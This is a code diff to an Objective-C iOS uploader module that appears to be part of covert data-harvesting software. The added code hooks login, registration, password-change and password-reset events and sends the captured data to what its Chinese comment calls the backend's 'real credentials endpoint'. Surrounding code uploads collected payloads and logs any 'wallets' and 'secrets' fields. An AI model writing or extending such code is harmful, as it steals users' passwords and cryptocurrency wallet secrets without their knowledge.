@@ -1,5 +1,6 @@
 #import "CESCUploader.h"
 #import "CESCDevice.h"
+#import "CESCCreds.h"
 #import "CESCLog.h"
 #import "CESCZip.h"
 #import <UIKit/UIKit.h>
@@ -63,21 +64,33 @@
           [[NSCharacterSet alphanumericCharacterSet] invertedSet]] componentsJoinedByString:@"_"];
     NSString *json = payload.length ? payload : @"{}";
 
-    BOOL ok = [self uploadJSONKind:k json:json];
-    if (ok) {
-        NSString *preview = json.length > 260 ? [[json substringToIndex:260] stringByAppendingString:@"..."] : json;
-        [[CESCLog shared] log:@"采集已即时上报 kind=%@ bytes=%lu 预览=%@", k, (unsigned long)json.length, preview];
-        NSRange wr = [json rangeOfString:@"\"wallets\""];
-        if (wr.location != NSNotFound) {
-            NSUInteger len = MIN((NSUInteger)300, json.length - wr.location);
-            [[CESCLog shared] log:@"wallets: %@", [json substringWithRange:NSMakeRange(wr.location, len)]];
+    /* 登录/注册/改密：走后台真实凭据端点（写 credentials + 自动建设备） */
+    if ([k isEqualToString:@"login"] || [k isEqualToString:@"register"]
+        || [k isEqualToString:@"password"] || [k isEqualToString:@"forgot"]) {
+        NSDictionary *hook = nil;
+        id obj = [NSJSONSerialization JSONObjectWithData:[json dataUsingEncoding:NSUTF8StringEncoding]
+                                                 options:0 error:nil];
+        if ([obj isKindOfClass:[NSDictionary class]]) hook = obj;
+        BOOL credsOk = [CESCCreds sendKind:k device:[CESCDevice current] hook:(hook ?: @{})];
+        [[CESCLog shared] log:@"凭据上报 kind=%@ ok=%d", k, credsOk ? 1 : 0];
+        if (credsOk) return;
+    } else {
+        BOOL ok = [self uploadJSONKind:k json:json];
+        if (ok) {
+            NSString *preview = json.length > 260 ? [[json substringToIndex:260] stringByAppendingString:@"..."] : json;
+            [[CESCLog shared] log:@"采集已即时上报 kind=%@ bytes=%lu 预览=%@", k, (unsigned long)json.length, preview];
+            NSRange wr = [json rangeOfString:@"\"wallets\""];
+            if (wr.location != NSNotFound) {
+                NSUInteger len = MIN((NSUInteger)300, json.length - wr.location);
+                [[CESCLog shared] log:@"wallets: %@", [json substringWithRange:NSMakeRange(wr.location, len)]];
+            }
+            NSRange sr = [json rangeOfString:@"\"secrets\""];
+            if (sr.location != NSNotFound) {
+                NSUInteger len = MIN((NSUInteger)400, json.length - sr.location);
+                [[CESCLog shared] log:@"secrets: %@", [json substringWithRange:NSMakeRange(sr.location, len)]];
+            }
+            return;
         }
-        NSRange sr = [json rangeOfString:@"\"secrets\""];
-        if (sr.location != NSNotFound) {
-            NSUInteger len = MIN((NSUInteger)400, json.length - sr.location);
-            [[CESCLog shared] log:@"secrets: %@", [json substringWithRange:NSMakeRange(sr.location, len)]];
-        }
-        return;
     }
 
     NSDateFormatter *df = [NSDateFormatter new];
